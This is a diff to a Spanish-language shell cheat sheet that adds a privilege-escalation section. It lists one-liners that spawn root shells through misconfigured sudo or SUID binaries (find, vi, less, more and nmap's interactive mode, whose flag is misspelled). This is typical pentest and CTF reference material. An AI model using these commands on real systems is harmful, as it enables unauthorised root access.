@@ -25,3 +25,21 @@
 `stty rows <num> columns <cols>`
 
 `alias ll='ls -lAh --color=auto'`
+
+# Escalar privilegios:
+## En caso de haber otorgado permisos SUID a cosas que no deberían, probar los siguientes ejemplos:
+sudo find /etc -exec sh -i \;
+
+sudo vi
+:shell
+
+sudo less file.txt
+!bash
+
+sudo more long_file.txt
+!bash
+
+En versiones de la 2.02 a la 5.21 de nmap:
+nmap --iteractive
+!sh
+
